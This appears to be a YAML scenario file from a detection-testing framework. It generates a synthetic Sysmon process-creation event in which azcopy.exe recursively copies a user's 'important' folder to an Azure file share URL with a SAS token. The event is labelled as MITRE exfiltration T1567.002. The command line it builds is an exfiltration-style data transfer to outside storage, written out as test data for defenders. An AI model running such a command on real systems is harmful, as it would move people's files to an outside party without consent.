@@ -1,0 +1,122 @@
+type: scenario
+description: |
+  A user runs AzCopy, Microsoft's command-line utility for Azure Storage,
+  to copy a local directory to an Azure file share. Sysmon EID 1 (Process
+  Create) records azcopy.exe starting from a directory in the user's
+  profile, for example Downloads, at High integrity, with a `copy` command
+  that names a local directory, for example important under the user's
+  profile, and an Azure file share URL carrying a shared access signature
+  (SAS) token, with the --recursive option. The event carries the
+  parent's process ID but no parent image or command line.
+  It records the command, not whether the transfer succeeded.
+tags: [eid1, azcopy]
+mitre:
+  tactics: [exfiltration]
+  techniques: [T1567.002]
+
+state:
+  domain_short:        CORP
+  domain_tld:          local
+  domain_short_lower:  fn.lower(ref.domain_short)
+  domain_fqdn:         "${ref.domain_short_lower}.${ref.domain_tld}"
+  computer:            gen.hostname(class=windows-workstation, domain=ref.domain_fqdn)
+  sysmon_pid:          gen.int(min=1000, max=4000)
+  sysmon_tid:          gen.int(min=1000, max=9999)
+  event_record_id:     gen.int(min=5000, max=99999)
+  user_name:           gen.username()
+  user:                "${ref.domain_short}\\${ref.user_name}"
+  logon_guid_raw:      fn.upper(gen.uuid())
+  logon_guid:          "{${ref.logon_guid_raw}}"
+  logon_id_hex:        gen.hex(len=5, case=lower)
+  logon_id:            "0x${ref.logon_id_hex}"
+  process_guid_raw:    fn.upper(gen.uuid())
+  process_guid:        "{${ref.process_guid_raw}}"
+  process_id:          gen.int(min=4001, max=6999)
+  parent_process_id:   gen.int(min=7000, max=9999)
+  tool_dir:            "C:\\Users\\${ref.user_name}\\Downloads"
+  image:               "${ref.tool_dir}\\azcopy.exe"
+  current_directory:   "${ref.tool_dir}\\"
+  source_path:         "C:\\users\\${ref.user_name}\\important"
+  share_url:           "https://rtaitstorage.file.core.windows.net/test/"
+  # The SAS signature is a generated stand-in in the captured layout:
+  # 44 Base64 characters with "/" and "=" percent-encoded as %%2F and %%3D.
+  sas_sig_1:           gen.regex(pattern=[A-Za-z0-9]{17})
+  sas_sig_2:           gen.regex(pattern=[A-Za-z0-9]{22})
+  sas_sig_3:           gen.regex(pattern=[AEIMQUYcgkosw048])
+  sas_signature:       "%%2F${ref.sas_sig_1}%%2F${ref.sas_sig_2}%%2F${ref.sas_sig_3}%%3D"
+  sas_token:           "sv=2022-11-02&ss=bfqt&srt=sco&sp=rwdlacupiytfx&se=2024-11-20T02:08:45Z&st=2024-11-19T18:08:45Z&spr=https&sig=${ref.sas_signature}"
+  command_line:        "azcopy.exe copy \"${ref.source_path}\" \"${ref.share_url}?${ref.sas_token}\" --recursive"
+
+steps:
+  - emit:
+      event_type: windows.wineventlog@v1
+      fields:
+        System:
+          Provider:
+            "@Name": Microsoft-Windows-Sysmon
+            "@Guid": "{5770385F-C22A-43E0-BF4C-06F5698FFBD9}"
+          EventID: 1
+          Version: 5
+          Level: 4
+          Task: 1
+          Opcode: 0
+          Keywords: "0x8000000000000000"
+          TimeCreated:
+            "@SystemTime": gen.timestamp(format=wineventlog)
+          EventRecordID: ref.event_record_id
+          Correlation: {}
+          Execution:
+            "@ProcessID": ref.sysmon_pid
+            "@ThreadID": ref.sysmon_tid
+          Channel: Microsoft-Windows-Sysmon/Operational
+          Computer: ref.computer
+          Security:
+            "@UserID": S-1-5-18
+        EventData:
+          Data:
+            - "@Name": RuleName
+              "#text": "-"
+            - "@Name": UtcTime
+              "#text": gen.timestamp(format=sysmon)
+            - "@Name": ProcessGuid
+              "#text": ref.process_guid
+            - "@Name": ProcessId
+              "#text": ref.process_id
+            - "@Name": Image
+              "#text": ref.image
+            - "@Name": FileVersion
+              "#text": "-"
+            - "@Name": Description
+              "#text": "-"
+            - "@Name": Product
+              "#text": "-"
+            - "@Name": Company
+              "#text": "-"
+            - "@Name": OriginalFileName
+              "#text": "-"
+            - "@Name": CommandLine
+              "#text": ref.command_line
+            - "@Name": CurrentDirectory
+              "#text": ref.current_directory
+            - "@Name": User
+              "#text": ref.user
+            - "@Name": LogonGuid
+              "#text": ref.logon_guid
+            - "@Name": LogonId
+              "#text": ref.logon_id
+            - "@Name": TerminalSessionId
+              "#text": 1
+            - "@Name": IntegrityLevel
+              "#text": High
+            - "@Name": Hashes
+              "#text": "MD5=6211C80B0227EE939306D66B5C118531,SHA256=7A00078830E4ED87048240982EE6CE8C213CC542F7F829EEC9273064695CCEB1,IMPHASH=B196866F0BF37F1F128FA153413B744F"
+            - "@Name": ParentProcessGuid
+              "#text": "{00000000-0000-0000-0000-000000000000}"
+            - "@Name": ParentProcessId
+              "#text": ref.parent_process_id
+            - "@Name": ParentImage
+              "#text": "-"
+            - "@Name": ParentCommandLine
+              "#text": "-"
+            - "@Name": ParentUser
+              "#text": "-"
